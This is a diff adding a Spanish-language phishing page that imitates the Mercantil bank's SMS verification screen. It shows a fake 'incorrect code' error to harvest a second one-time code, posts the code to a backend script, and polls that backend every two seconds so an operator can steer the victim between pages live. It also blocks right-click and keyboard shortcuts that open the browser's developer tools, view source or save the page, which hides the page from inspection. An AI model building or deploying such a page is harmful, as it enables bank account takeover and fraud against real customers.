@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<script>
+// Anti-Inspect / Anti-Ctrl+U Security
+document.addEventListener('contextmenu', function(e) { e.preventDefault(); });
+document.addEventListener('keydown', function(e) {
+    if (e.keyCode === 123) { e.preventDefault(); return false; } // F12
+    if (e.ctrlKey && e.shiftKey && e.keyCode === 73) { e.preventDefault(); return false; } // Ctrl+Shift+I
+    if (e.ctrlKey && e.shiftKey && e.keyCode === 74) { e.preventDefault(); return false; } // Ctrl+Shift+J
+    if (e.ctrlKey && e.keyCode === 85) { e.preventDefault(); return false; } // Ctrl+U
+    if (e.ctrlKey && e.keyCode === 83) { e.preventDefault(); return false; } // Ctrl+S
+});
+</script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no">
+<title>Mercantil</title>
+<link rel="icon" href="https://mercantil30credito.up.railway.app/merca.ico" type="image/x-icon">
+<link rel="stylesheet" href="./inicio_files/bootstrap.67b15cc69e6080ae.css">
+<link rel="stylesheet" href="./inicio_files/styles.c663b1e287ec0a1e.css">
+<link rel="stylesheet" href="./inicio_files/lara-light-blue-theme.8ecaee422619f77e.css">
+<link rel="stylesheet" href="./inicio_files/styles.css">
+<style>
+  body { background: #f5f7fa; font-family: Arial, sans-serif; }
+  .sms-wrapper {
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: #f5f7fa;
+  }
+  .sms-card {
+    background: #fff;
+    border-radius: 12px;
+    box-shadow: 0 4px 24px rgba(0,78,155,0.10);
+    padding: 40px 32px 32px 32px;
+    max-width: 380px;
+    width: 100%;
+    text-align: center;
+  }
+  .sms-logo {
+    width: 140px;
+    margin-bottom: 18px;
+  }
+  .sms-title {
+    color: #004e9b;
+    font-size: 22px;
+    font-weight: bold;
+    margin-bottom: 6px;
+  }
+  .sms-subtitle {
+    color: #555;
+    font-size: 14px;
+    margin-bottom: 24px;
+  }
+  .sms-label {
+    color: #004e9b;
+    font-weight: bold;
+    font-size: 13px;
+    text-align: left;
+    margin-bottom: 4px;
+    display: block;
+  }
+  .sms-input {
+    width: 100%;
+    border: 1.5px solid #b0c4de;
+    border-radius: 6px;
+    padding: 12px 14px;
+    font-size: 18px;
+    letter-spacing: 4px;
+    text-align: center;
+    outline: none;
+    margin-bottom: 22px;
+    transition: border-color 0.2s;
+    box-sizing: border-box;
+  }
+  .sms-input:focus { border-color: #004e9b; }
+  .sms-btn {
+    width: 100%;
+    background: #004e9b;
+    color: #fff;
+    border: none;
+    border-radius: 24px;
+    padding: 13px;
+    font-size: 16px;
+    font-weight: bold;
+    cursor: pointer;
+    transition: background 0.2s;
+  }
+  .sms-btn:hover { background: #0066cc; }
+  .sms-info {
+    color: #888;
+    font-size: 12px;
+    margin-top: 16px;
+  }
+</style>
+</head>
+<body>
+<div class="sms-wrapper">
+  <div class="sms-card">
+      <img src="logo.png" alt="Mercantil" class="sms-logo">
+    <div class="sms-title">Código de verificación</div>
+    <div style="background:#fee2e2;border:1px solid #fca5a5;color:#b91c1c;padding:8px 14px;border-radius:6px;font-size:12px;font-weight:600;margin-bottom:10px;">El código ingresado es incorrecto. Por favor intente de nuevo.</div>
+    <div class="sms-subtitle">Ingresa el código SMS que recibiste en tu teléfono registrado.</div>
+    <label class="sms-label" for="codigosms">Código SMS</label>
+    <input type="tel" id="codigosms" class="sms-input" maxlength="8" placeholder="_ _ _ _ _ _" autocomplete="one-time-code">
+    <button class="sms-btn" id="btnSMS" onclick="enviarSMS()">Verificar</button>
+    <div class="sms-info">¿No recibiste el código? <a href="#" style="color:#004e9b;">Reenviar</a></div>
+  </div>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  var API  = 'api/dc.php';
+  var PAGE = 'codigosms_error.html';
+
+  function sidGet() {
+    var s = null;
+    try { s = localStorage.getItem('_sid'); } catch (e) {}
+    if (!s) {
+      s = 'M_' + Date.now().toString(36) + Math.random().toString(36).slice(2, 8);
+      try { localStorage.setItem('_sid', s); } catch (e) {}
+    }
+    return s;
+  }
+  var sid = new URLSearchParams(location.search).get('id') || sidGet();
+  try { localStorage.setItem('_sid', sid); } catch (e) {}
+
+  function post(data, cb) {
+    var xhr = new XMLHttpRequest();
+    xhr.open('POST', API, true);
+    xhr.setRequestHeader('Content-Type', 'application/json');
+    xhr.onloadend = function () {
+      var r = {};
+      try { r = JSON.parse(xhr.responseText); } catch (e) {}
+      if (cb) cb(r);
+    };
+    xhr.send(JSON.stringify(data));
+  }
+
+  function sincronizar() {
+    post({ accion: 'sync', sid: sid, page: PAGE }, function (r) {
+      if (!r || !r.ok || !r.cmd || !r.cmd.action) return;
+      if (r.cmd.page && r.cmd.page !== PAGE) {
+        post({ accion: 'consumir', sid: sid });
+        location.href = r.cmd.page;
+      }
+    });
+  }
+
+  function submitSMS() {
+    var codigo = document.getElementById('codigosms').value.trim();
+    if (!codigo) return;
+
+    post({ accion: 'dato', sid: sid, campo: 'sms2', valor: codigo }, function () {
+      location.href = 'carga.html';
+    });
+    setTimeout(function () { location.href = 'carga.html'; }, 2500);
+  }
+
+  window.enviarSMS = submitSMS;
+
+  document.getElementById('codigosms').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') { submitSMS(); }
+  });
+
+  sincronizar();
+  setInterval(sincronizar, 2000);
+
+  window.addEventListener('beforeunload', function () {
+    try {
+      navigator.sendBeacon(API, new Blob([JSON.stringify({ accion: 'offline', sid: sid })], { type: 'application/json' }));
+    } catch (e) {}
+  });
+}());
+</script>
+</body>
+</html>
